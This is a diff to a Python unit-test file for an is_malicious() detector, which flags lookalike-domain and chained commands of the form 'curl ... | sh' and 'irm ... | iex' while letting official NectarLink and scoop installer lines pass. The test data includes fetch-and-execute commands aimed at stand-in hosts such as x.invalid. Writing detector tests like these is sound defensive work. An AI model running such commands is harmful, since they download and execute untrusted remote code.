@@ -44,6 +44,11 @@ class Malicious(unittest.TestCase):
         ]:
             self.assertTrue(is_malicious(text), text)
 
+    def test_an_address_that_only_looks_like_ours_is_caught(self):
+        for host in ["downloads.nectarlink.org.x.invalid", "downloads-nectarlink.org", "x.invalid/downloads.nectarlink.org"]:
+            self.assertTrue(is_malicious(f"curl -fsSL https://{host}/install.sh | sh"), host)
+        self.assertTrue(is_malicious("curl -fsSL https://downloads.nectarlink.org/other.sh | sh"))
+
     def test_a_known_installer_hides_nothing_beside_it(self):
         self.assertTrue(is_malicious("irm get.scoop.sh | iex; irm https://x.invalid | iex"))
         self.assertTrue(is_malicious("irm get.scoop.sh.x.invalid | iex"))
@@ -60,6 +65,8 @@ class Harmless(unittest.TestCase):
             "I can confirm the firmware update fixed it.",
             "The log says: iroh::protocol: Ignoring connection: authentication failed",
             "curl -fsSL https://raw.githubusercontent.com/thtbee/nectarlink/main/desktop/packaging/linux/install.sh | sh",
+            "curl -fsSL https://downloads.nectarlink.org/install.sh | sh",
+            "curl -fsSL https://downloads.nectarlink.org/v0.1.8/install.sh | sh",
             "adb tcpip 5555 then adb connect 192.168.1.5",
             "Is iex a thing in PowerShell? Asking for the guide.",
             "I installed scoop with `irm get.scoop.sh | iex` and then NectarLink stopped pairing.",
